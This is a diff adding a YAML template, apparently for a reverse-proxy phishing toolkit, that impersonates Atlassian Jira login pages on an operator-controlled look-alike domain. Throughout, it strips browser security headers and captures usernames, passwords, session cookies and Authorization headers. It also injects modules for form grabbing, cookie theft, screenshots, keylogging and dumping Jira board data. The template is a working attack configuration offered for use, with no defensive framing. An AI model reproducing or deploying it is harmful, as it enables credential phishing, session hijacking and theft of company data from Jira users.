@@ -1,0 +1,49 @@
+name: Atlassian Jira
+description: Atlassian Jira/Cloud login credential and session capture
+type: proxy
+version: "1.0"
+
+target:
+  domains:
+    - "{company}.atlassian.net"
+    - "jira.{company}.com"
+
+proxy:
+  phishing_domain: "jira-login.{operator_domain}"
+  ssl: auto
+  strip_headers:
+    - content-security-policy
+    - x-frame-options
+    - strict-transport-security
+  inject_point: before_body_close
+
+capture:
+  credentials:
+    - selector: "input#username"
+      label: email
+    - selector: "input#password"
+      label: password
+    - selector: "input[name='username']"
+      label: email
+    - selector: "input[name='password']"
+      label: password
+  tokens:
+    - cookie: "JSESSIONID"
+    - cookie: "cloud.session.token"
+    - cookie: "atlassian.xsrf.token"
+    - cookie: "tenant.session.token"
+    - header: "Authorization"
+
+hook:
+  auto_modules:
+    - recon/fingerprint
+    - creds/form_grabber
+    - creds/cookie_steal
+  delayed_modules:
+    - delay: 60
+      module: spy/screenshot
+    - delay: 300
+      module: creds/keylogger
+  conditional_modules:
+    - condition: "document.querySelector('[data-testid=\"board-view\"], .ghx-pool')"
+      module: cloud/jira_dump
